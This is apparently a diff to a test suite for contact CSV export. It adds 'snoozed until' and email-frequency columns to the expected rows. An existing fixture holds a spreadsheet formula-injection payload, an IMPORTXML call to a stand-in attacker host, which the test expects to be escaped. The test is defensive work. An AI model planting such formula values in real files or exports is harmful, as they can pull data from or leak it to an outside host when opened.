@@ -109,6 +109,7 @@ describe("CSV export escaping and serialization", () => {
 
     const createdAt = DateTime.makeUnsafe("2026-06-01T12:00:00.000Z");
     const optedOutAt = DateTime.makeUnsafe("2026-06-02T08:30:00.000Z");
+    const snoozedUntil = DateTime.makeUnsafe("2026-07-01T12:00:00.000Z");
 
     const csv =
       formatContactCsvHeader(fields, lists) +
@@ -117,6 +118,7 @@ describe("CSV export escaping and serialization", () => {
           {
             createdAt,
             email: "ada@example.com",
+            emailFrequency: "weekly",
             fields: {
               company: '=IMPORTXML("http://evil.example","//a")',
               joined_on: "2026-05-15",
@@ -124,6 +126,7 @@ describe("CSV export escaping and serialization", () => {
               vip: true,
             },
             optedOutAt: null,
+            snoozedUntil,
             subscriptions: new Map([
               [LIST_NEWSLETTER, "subscribed"],
               [LIST_UPDATES, "pending"],
@@ -132,11 +135,13 @@ describe("CSV export escaping and serialization", () => {
           {
             createdAt,
             email: "grace@example.com",
+            emailFrequency: "monthly",
             fields: {
               company: "Hopper, Inc.\nLine 2",
               vip: false,
             },
             optedOutAt,
+            snoozedUntil: null,
             subscriptions: new Map([[LIST_ANNOUNCEMENTS, "unsubscribed"]]),
           },
         ],
@@ -156,6 +161,8 @@ describe("CSV export escaping and serialization", () => {
         "email",
         "created_at",
         "opted_out_at",
+        "snoozed_until",
+        "email_frequency",
         "company",
         "seats",
         "joined_on",
@@ -168,6 +175,8 @@ describe("CSV export escaping and serialization", () => {
         "ada@example.com",
         "2026-06-01T12:00:00.000Z",
         "",
+        "2026-07-01T12:00:00.000Z",
+        "weekly",
         '\'=IMPORTXML("http://evil.example","//a")',
         "'-12",
         "2026-05-15",
@@ -180,6 +189,8 @@ describe("CSV export escaping and serialization", () => {
         "grace@example.com",
         "2026-06-01T12:00:00.000Z",
         "2026-06-02T08:30:00.000Z",
+        "",
+        "monthly",
         "Hopper, Inc.\nLine 2",
         "",
         "",
@@ -202,7 +213,7 @@ describe("CSV export escaping and serialization", () => {
         [],
         []
       ),
-      "plain@example.com,2026-06-01T12:00:00.000Z,\r\n"
+      "plain@example.com,2026-06-01T12:00:00.000Z,,,all\r\n"
     );
   });
 
@@ -221,7 +232,7 @@ describe("CSV export escaping and serialization", () => {
         [{ key: "constructor" }, { key: "toString" }],
         []
       ),
-      "proto@example.com,2026-06-01T12:00:00.000Z,,,\r\n"
+      "proto@example.com,2026-06-01T12:00:00.000Z,,,all,,\r\n"
     );
   });
 
